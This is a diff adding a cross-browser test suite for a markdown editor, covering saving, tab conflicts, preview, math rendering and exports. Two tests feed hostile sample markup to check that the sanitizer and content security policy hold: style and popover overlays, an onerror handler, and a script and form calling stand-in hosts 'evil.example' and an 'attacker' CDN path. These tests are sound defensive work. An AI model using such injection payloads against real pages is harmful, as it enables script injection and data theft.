@@ -1,0 +1,237 @@
+// The app in Chromium, Firefox and WebKit (`make test-browser`, part of `make test`): what happens to
+// the visitor's document, what a hostile one can do, and what the preview and the exports contain.
+import assert from 'node:assert/strict';
+import test, { after, before, describe } from 'node:test';
+
+import { launch, until } from './harness.mjs';
+
+const RUNNING = 'markdown-editor-preview-running';
+
+for (const name of ['chromium', 'firefox', 'webkit']) {
+  describe(name, { concurrency: false }, () => {
+    let app;
+    before(async () => { app = await launch(name); });
+    after(() => app.close());
+    const scenario = (title, run, { stored = 'MINE', init } = {}) => test(title, { timeout: 90000 }, async () => {
+      const visitor = await app.visitor(stored, init);
+      try { await run(visitor); } finally { app.site.page = (html) => html; await visitor.close(); }
+    });
+
+    scenario('a page closed while it starts keeps the document', async ({ store, tab }) => {
+      for (let n = 0; n < 3; n++) await (await tab({ wait: false })).leave();
+      await new Promise((done) => { setTimeout(done, 300); });
+      assert.equal(await store.get(), 'MINE');
+    });
+
+    scenario('undo after a load does not empty the document', async ({ store, tab }) => {
+      const { editor, text } = await tab();
+      await editor('undo');
+      assert.equal(await text(), 'MINE');
+      assert.equal(await store.get(), 'MINE');
+    });
+
+    scenario('a tab with no edits never writes over another tab', async ({ store, tab }) => {
+      const idle = await tab();
+      const busy = await tab();
+      await busy.type('newer work');
+      await idle.page.waitForSelector('#conflict-bar', { state: 'visible' });
+      await idle.leave();
+      await new Promise((done) => { setTimeout(done, 300); });
+      assert.equal(await store.get(), 'newer work');
+    });
+
+    scenario('two edited tabs: neither text is lost, and the visitor picks one', async ({ store, tab }) => {
+      const first = await tab();
+      const second = await tab();
+      await first.type('from the first');
+      await second.type('from the second');
+      assert.equal(await store.get(), 'from the first');
+      assert.match(await second.page.textContent('#save-state'), /Not saved/);
+      await second.page.click('#btn-keep-mine');
+      assert.equal(await store.get(), 'from the second');
+      await first.page.click('#btn-use-other');
+      assert.equal(await first.text(), 'from the second');
+      await first.editor('undo');
+      assert.equal(await first.text(), 'from the first');
+    });
+
+    scenario('a save the browser refuses stays on screen until one works', async ({ tab }) => {
+      const { page, type } = await tab();
+      await page.evaluate(() => { window.realSet = Storage.prototype.setItem; Storage.prototype.setItem = () => { throw new Error('QuotaExceededError'); }; });
+      await type('too big');
+      assert.match(await page.textContent('#save-state'), /Not saved/);
+      await page.evaluate(() => { Storage.prototype.setItem = window.realSet; });
+      await type('fits');
+      assert.ok(!await page.isVisible('#save-state'));
+    });
+
+    scenario('a document whose preview never finished opens without it', async ({ store, tab }) => {
+      await store.set('1', RUNNING);
+      const { page, html } = await tab();
+      assert.ok(await page.isVisible('#preview-bar'));
+      assert.equal((await html()).trim(), '');
+      await page.click('#btn-download-html');
+      assert.match(await page.textContent('body > #notification'), /Nothing to export/);
+      await page.click('#btn-show-preview');
+      assert.match(await html(), /MINE/);
+      await until(async () => await store.get(RUNNING) === null, 'the finished preview takes its mark off');
+    });
+
+    scenario('a preview that takes seconds pauses, and the document is saved', async ({ store, tab }) => {
+      const { page, type } = await tab();
+      assert.ok(await page.isVisible('#preview-bar'));
+      await type('MINE, edited');
+      assert.equal(await store.get(), 'MINE, edited');
+      assert.doesNotMatch(await page.innerHTML('#preview'), /edited/);
+    }, { init: () => { let now = 0; performance.now = () => { now += 6000; return now; }; } });
+
+    scenario('a document the parser cannot handle is saved and says so', async ({ store, tab }) => {
+      const { page, type } = await tab();
+      const deep = '>'.repeat(20000);
+      await type(deep);
+      assert.equal(await store.get(), deep);
+      assert.match(await page.textContent('#preview'), /could not be previewed/);
+      await page.click('#btn-download-txt');
+      assert.match(await page.textContent('body > #notification'), /Nothing to export/);
+      await type('fine again');
+      await until(async () => /fine again/.test(await page.innerHTML('#preview')), 'the preview comes back');
+    });
+
+    scenario('a hostile document cannot restyle, cover, press or lay a trap in the app', async ({ blocked, tab }) => {
+      const { page, drop } = await tab();
+      await drop('hostile.md', [
+        '<style>.app{display:none}</style><form action="https://evil.example"><b>kept</b></form>',
+        '<button popovertarget="cover">x</button><div id="cover" popover="manual">fake</div>',
+        '<label for="btn-toggle-theme">Read more</label><img src="x" onerror="window.pwned=1">',
+        '<div id="fixed" style="position:fixed;inset:0;columns:3;column-width:1px;color:red">z</div>',
+        '<div id="notification">y</div>'].join(''));
+      await page.waitForSelector('#preview b');
+      assert.ok(await page.isVisible('.app'));
+      assert.equal(await page.locator('#preview').locator('style, form, [popover], [popovertarget], [for], [onerror]').count(), 0);
+      const fixed = await page.evaluate(() => {
+        const box = document.getElementById('fixed');
+        const pane = document.querySelector('.preview-pane').getBoundingClientRect();
+        return { style: box.getAttribute('style'), inside: box.getBoundingClientRect().left >= pane.left - 1 };
+      });
+      assert.doesNotMatch(fixed.style, /column/);
+      assert.match(fixed.style, /color/);
+      assert.ok(fixed.inside);
+      assert.match(await page.textContent('body > #notification'), /Opened hostile\.md/);
+      assert.equal(await page.evaluate(() => window.pwned), undefined);
+      assert.deepEqual(blocked.filter((url) => url.includes('evil')), []);
+    });
+
+    scenario('the CSP holds even for markup the sanitizer never saw', async ({ blocked, tab }) => {
+      const { page } = await tab();
+      await page.evaluate(() => {
+        document.querySelector('#preview').innerHTML = '<iframe srcdoc="<script src=https://cdn.jsdelivr.net/gh/attacker/x/x.js></script>"></iframe><form id="post" action="https://evil.example/" method="post"><button id="send">x</button></form>';
+        document.getElementById('send').click();
+      });
+      await page.waitForTimeout(500);
+      assert.deepEqual(blocked.filter((url) => /attacker|evil/.test(url)), []);
+    });
+
+    scenario('math reaches KaTeX as it was written', async ({ tab }) => {
+      const { page, type } = await tab();
+      await type('$a_1 < b_1$, $f\'(x) = x^2$, $\\{ x_1 \\}$, $a_1*b_1 + c_1*d_1$\n\n$$\n\\begin{pmatrix} a & b \\\\ c & d \\end{pmatrix}\n$$\n');
+      const math = await page.evaluate(() => ({ count: document.querySelectorAll('#preview .katex').length, errors: document.querySelectorAll('#preview .katex-error').length, rows: document.querySelectorAll('#preview mtable mtr').length, text: document.querySelector('#preview').textContent }));
+      assert.deepEqual([math.count, math.errors, math.rows], [5, 0, 2]);
+      assert.doesNotMatch(math.text, /amp;|<br>/);
+    });
+
+    scenario('dollar signs in ordinary text are left alone', async ({ tab }) => {
+      const { page, type } = await tab();
+      await type('[report](https://h.example/api?$filter=a_b&$top=5)\n\nAdd $HOME/bin to $PATH first, from $5-`keep me`$6, ~$175k-$185k.\n\n<!--CODE_BLOCK_7-->');
+      assert.equal(await page.getAttribute('#preview a', 'href'), 'https://h.example/api?$filter=a_b&$top=5');
+      const text = await page.textContent('#preview');
+      assert.match(text, /Add \$HOME\/bin to \$PATH first, from \$5-keep me\$6, ~\$175k-\$185k\./);
+      assert.doesNotMatch(text, /undefined/);
+      assert.equal(await page.locator('#preview .katex').count(), 0);
+    });
+
+    scenario('links to headings work, and a heading cannot take an id of the app', async ({ tab }) => {
+      const { page, type } = await tab();
+      await type(`[a](#preview) [b](#target) [c](#%F0%9F%A7%AE-math) [d](#-math) [e](#own)\n\n# Preview\n\n## Target\n\n## 🧮 Math\n\n<h2 id="own">Own</h2>\n\n${'text\n\n'.repeat(80)}`);
+      const found = await page.evaluate(() => [...document.querySelectorAll('#preview a')].map((a) => document.getElementById(decodeURIComponent(a.getAttribute('href').slice(1)))?.textContent));
+      assert.deepEqual(found, ['Preview', 'Target', '🧮 Math', '🧮 Math', 'Own']);
+      assert.equal(await page.locator('[id="preview"]').count(), 1);
+    });
+
+    scenario('the HTML and TXT exports carry each formula once', async ({ tab }) => {
+      const { type, download } = await tab();
+      await type('Area is $x^2$ here.');
+      const html = String(await download('#btn-download-html'));
+      assert.match(html, /<math/);
+      assert.doesNotMatch(html, /katex-html/);
+      assert.match(String(await download('#btn-download-txt')), /Area is \$x\^2\$ here\./);
+    });
+
+    scenario('printing lays out the whole document', async ({ tab }) => {
+      const { page, type } = await tab();
+      await type('a paragraph\n\n'.repeat(300));
+      await page.emulateMedia({ media: 'print' });
+      const height = await page.evaluate(() => document.documentElement.scrollHeight);
+      assert.ok(height > 8000, `only ${height}px would reach the paper`);
+      assert.ok(!await page.isVisible('.header'));
+    });
+
+    scenario('a PDF of a task list in the dark theme is small, and nothing is left in the page', async ({ csp, tab }) => {
+      const { page, type, download } = await tab();
+      await page.click('#btn-toggle-theme');
+      await type(`- [x] done\n- [ ] open\n\n${'a paragraph\n\n'.repeat(120)}`);
+      const pdf = await download('#btn-download-pdf');
+      assert.ok(pdf.length > 20000 && pdf.length < 3e6, `${pdf.length} bytes`);
+      assert.equal(pdf.subarray(0, 5).toString(), '%PDF-');
+      assert.equal(await page.locator('.pdf-page, .html2canvas-container').count(), 0);
+      assert.deepEqual(csp, []);
+    });
+
+    scenario('a PDF export that fails leaves nothing over the app', async ({ tab }) => {
+      const { page, type } = await tab();
+      await type('<div style="position:fixed;inset:0;background:color-mix(in srgb, red, blue)">x</div>');
+      await page.click('#btn-download-pdf');
+      await until(async () => /failed|downloaded/.test(await page.textContent('body > #notification')), 'the export ends');
+      assert.equal(await page.locator('.pdf-page, .html2canvas-container').count(), 0);
+      await page.click('#btn-toggle-theme');
+    });
+
+    scenario('an opened file asks before replacing edits, and undo brings them back', async ({ dialogs, tab }) => {
+      const { drop, editor, text, type } = await tab();
+      await type('edited');
+      await drop('a.md', '# A\r\nb');
+      await until(async () => await text() === '# A\nb', 'the file opens');
+      assert.equal(dialogs.length, 1);
+      await editor('undo');
+      assert.equal(await text(), 'edited');
+      await editor('redo');
+      await drop('b.md', 'B');
+      await until(async () => await text() === 'B', 'the second file opens');
+      assert.equal(dialogs.length, 1, 'an unedited file is replaced without asking');
+    });
+
+    scenario('a page from an earlier release reloads once, and the document survives', async ({ store, tab }) => {
+      let served = 0;
+      app.site.page = (html) => { served += 1; return html.replace(/<div id="conflict-bar"[\s\S]*?<\/div>/, ''); };
+      const { page } = await tab({ wait: false });
+      await page.waitForTimeout(1500);
+      assert.equal(served, 2);
+      assert.equal(await store.get(), 'MINE');
+    });
+
+    scenario('the welcome document renders whole, and is saved only once it is edited', async ({ csp, errors, store, tab }) => {
+      const { page, type } = await tab();
+      await page.waitForSelector('#preview h1');
+      const seen = await page.evaluate(() => ({
+        footnotes: document.querySelectorAll('#preview .footnotes li').length,
+        formulas: document.querySelectorAll('#preview .katex').length,
+        broken: document.querySelectorAll('#preview .katex-error').length,
+        dead: [...document.querySelectorAll('#preview a[href^="#"]')].filter((a) => !document.getElementById(decodeURIComponent(a.getAttribute('href').slice(1)))).length,
+      }));
+      assert.deepEqual(seen, { footnotes: 3, formulas: 6, broken: 0, dead: 0 });
+      assert.equal(await store.get(), null);
+      assert.deepEqual([csp, errors], [[], []]);
+      await type('my own');
+      assert.equal(await store.get(), 'my own');
+    }, { stored: null });
+  });
+}
